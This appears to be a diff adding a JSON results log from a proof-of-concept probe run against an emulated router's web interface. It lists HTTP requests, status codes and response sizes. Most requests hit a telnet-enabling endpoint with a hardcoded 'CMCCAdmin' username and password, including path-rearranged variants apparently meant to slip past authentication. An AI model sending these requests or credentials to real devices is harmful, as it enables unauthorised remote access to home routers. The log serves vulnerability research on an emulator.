@@ -1,0 +1,101 @@
+{
+  "start": "2026-12-29T00:00:12+08:00",
+  "mode": "poc",
+  "port": 37201,
+  "port23": 52249,
+  "probes": {
+    "poc": {
+      "00_root": {
+        "method": "GET",
+        "path": "/",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 9336
+      },
+      "01_telnet_enc": {
+        "method": "GET",
+        "path": "/telnet.gch?usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1",
+        "curl_exit": 0,
+        "status": "500",
+        "response_bytes": 689
+      },
+      "02_telnet_wrong": {
+        "method": "GET",
+        "path": "/telnet.gch?usr=CMCCAdmin&psw=WrongPass123&cmd=1",
+        "curl_exit": 0,
+        "status": "500",
+        "response_bytes": 689
+      },
+      "03_path_enc": {
+        "method": "GET",
+        "path": "/usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1&telnet.gch",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 365
+      },
+      "04_path_raw": {
+        "method": "GET",
+        "path": "/usr=CMCCAdmin&psw=aDm8H%MdA&cmd=1&telnet.gch",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 365
+      },
+      "05_path_wrong": {
+        "method": "GET",
+        "path": "/usr=CMCCAdmin&psw=WrongPass123&cmd=1&telnet.gch",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 386
+      },
+      "06_getpage": {
+        "method": "GET",
+        "path": "/getpage.gch?pid=1002&nextpage=telnet.gch&usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 827
+      },
+      "07_unknown": {
+        "method": "GET",
+        "path": "/nonexistent.gch",
+        "curl_exit": 0,
+        "status": "404",
+        "response_bytes": 893
+      },
+      "08_pid701": {
+        "method": "GET",
+        "path": "/getpage.gch?pid=701",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 199
+      },
+      "09_pid700": {
+        "method": "GET",
+        "path": "/getpage.gch?pid=700",
+        "curl_exit": 52,
+        "status": null,
+        "response_bytes": 0
+      },
+      "10_index": {
+        "method": "GET",
+        "path": "/index.gch?usr=CMCCAdmin&psw=aDm8H%25MdA&cmd=1",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 199
+      },
+      "11_root_after": {
+        "method": "GET",
+        "path": "/",
+        "curl_exit": 0,
+        "status": "200",
+        "response_bytes": 9336
+      }
+    }
+  },
+  "cookie_sent": false,
+  "pid": 2579300,
+  "observations_complete": true,
+  "end": "2026-12-29T00:01:39+08:00",
+  "elapsed": 87.32,
+  "qemu_rc": 0,
+  "remaining": []
+}
